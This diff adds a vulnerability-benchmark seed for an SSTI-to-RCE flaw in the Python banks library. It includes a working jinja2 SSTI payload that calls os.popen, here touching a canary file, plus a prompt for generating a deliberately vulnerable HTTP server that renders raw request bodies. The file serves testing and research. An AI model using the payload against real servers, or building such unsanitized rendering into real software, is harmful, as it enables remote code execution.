@@ -1,0 +1,108 @@
+# FAITHFUL 1=2 seed (branch jkhelif/faithful-1eq2), authored 2026-07-04.
+# CVE-2026-44209 (banks): banks.Prompt renders its template text through a
+# NON-sandboxed jinja2 Environment, so an attacker-controlled template string is
+# server-side template injection -> RCE (CWE-94). Confirmed by inspecting the
+# installed package (banks==2.4.1): Prompt(text).text() renders the raw template;
+# `Prompt("{{ 7*7 }}").text()` returns "49". Exploit VERIFIED as-shipped:
+#   Prompt("{{ cycler.__init__.__globals__.os.popen('touch /tmp/vexds_pwned').read() }}").text()
+# creates the canary.
+# c.loc = the PUBLIC banks API Prompt.text; the buried sink is jinja2's template
+# render (Environment autoescape/non-sandboxed).
+#
+# V_spec NOTE: Prompt.text is an instance method. The CURRENT installed
+# _all_location_calls (faithful-verifiers addition) MATCHES the natural instance
+# form `Prompt(body).text()` (receiver resolves to the class Head via the
+# Head(...).attr rule). Verified empirically. No V_spec gap.
+seed_id: banks-cve-2026-44209
+language: python
+category: taint_style
+library:
+  purl: "pkg:pypi/banks"
+  version: "2.4.1"
+  python_version: "3.11"
+cve:
+  id: CVE-2026-44209
+  cwe: ["CWE-94"]
+  advisory_uri: "https://nvd.nist.gov/vuln/detail/CVE-2026-44209"
+  location:
+    module: banks
+    symbol: Prompt.text
+    # After `from banks import Prompt`. Instance-method form (see header GAP note).
+    fq_call: "Prompt.text"
+    safe_alternatives:
+      - jinja2.sandbox.SandboxedEnvironment
+  exploit:
+    kind: server_side_template_injection
+    expected_effect: arbitrary_code_execution
+    canonical_payload: |
+      {{ cycler.__init__.__globals__.os.popen('touch /tmp/vexds_pwned').read() }}
+synth:
+  prompt_template: |
+    Write a single-file Python 3.11 HTTP server (app.py) that is a CONSUMER of
+    the banks library and reproduces CVE-2026-44209 by DRIVING the library's
+    real, NON-sandboxed template renderer. Do NOT re-implement jinja2.
+
+    EXACT LIBRARY CALL (this exact form is the render; do nothing else for it):
+      from banks import Prompt
+      rendered = Prompt(body).text()
+    - `Prompt(body).text()` is SYNCHRONOUS on banks==2.4.1. `.text()` is a METHOD:
+      call it WITH parentheses; it RETURNS the rendered string directly. It is NOT
+      a property and NOT a coroutine.
+    - Do NOT await it. Do NOT use asyncio, `async def`, or any event loop.
+    - Do NOT use `AsyncPrompt`, and do NOT set BANKS_ASYNC_ENABLED. Use the plain
+      synchronous `Prompt` class ONLY. (banks ships both a sync `Prompt.text` and
+      an async `AsyncPrompt.text`; you MUST use the sync `Prompt` one.)
+    - Call `.text()` with NO arguments (no data dict is needed).
+    - `body` is the raw, unsanitized HTTP request body (attacker-controlled
+      template text). banks compiles it with `env.from_string(body)` in
+      `Prompt.__init__` and renders it through its non-sandboxed jinja2
+      Environment inside `.text()`, so a `{{ ... }}` expression EXECUTES.
+
+    Requirements:
+      - Expose HTTP POST /render using Python's built-in http.server. In do_POST,
+        read the raw request body and pass it UNMODIFIED to `Prompt(body).text()`.
+      - No sanitization or validation of the body.
+      - You MUST NOT import jinja2, and MUST NOT construct or execute any
+        Template/Environment yourself in app.py; the render happens INSIDE banks.
+      - Do NOT write /tmp/vexds_pwned yourself; the file must be created ONLY as a
+        side-effect of the SSTI rendering through banks.
+
+    PoC body (emit EXACTLY this canonical SSTI pattern as poc_body; it creates
+    /tmp/vexds_pwned when rendered):
+      {{ cycler.__init__.__globals__.os.popen('touch /tmp/vexds_pwned').read() }}
+  expected_entrypoint: "python app.py"
+  expected_port: 8234
+  poc:
+    method: POST
+    path: /render
+    content_type: text/plain
+verification:
+  v_dyn:
+    location_filename_substring: "app.py"
+    location_function_name: "do_POST"
+    side_effect_path: "/tmp/vexds_pwned"
+    timeout_seconds: 10
+    witness: filesystem
+    library_reach_file: "banks"
+    library_reach_function: "text"
+    require_library_reach: true
+  v_stat:
+    # Bandit's jinja2 rule (B701) fires on autoescape=False Environment
+    # construction in the APP, but the faithful app never constructs a jinja2
+    # Environment (banks does, internally), so B701 can never alert. Use Semgrep
+    # sink-presence over fq_call. bandit_rule kept as provenance only.
+    engine: semgrep
+    bandit_rule: B701
+  v_spec:
+    # Matched: Prompt(body).text() resolves via the Head(...).attr rule.
+    affected_must_contain_call_to: "Prompt.text"
+mutations:
+  - id: vcnp_remove_prompt_text
+    target_justification: vulnerable_code_not_present
+    description: "Rewrite every Prompt(...).text() render to use a jinja2.sandbox.SandboxedEnvironment (or drop the render). Postcondition: no Prompt.text render of attacker text remains in the AST."
+  - id: vcniep_dead_guard
+    target_justification: vulnerable_code_not_in_execute_path
+    description: "Wrap every statement containing the Prompt(...).text() render in `if False:`."
+  - id: vccnbca_constant_arg
+    target_justification: vulnerable_code_cannot_be_controlled_by_adversary
+    description: "Replace the template argument passed to Prompt(...) with the string literal 'const'. Postcondition: every location call takes only constant arguments."
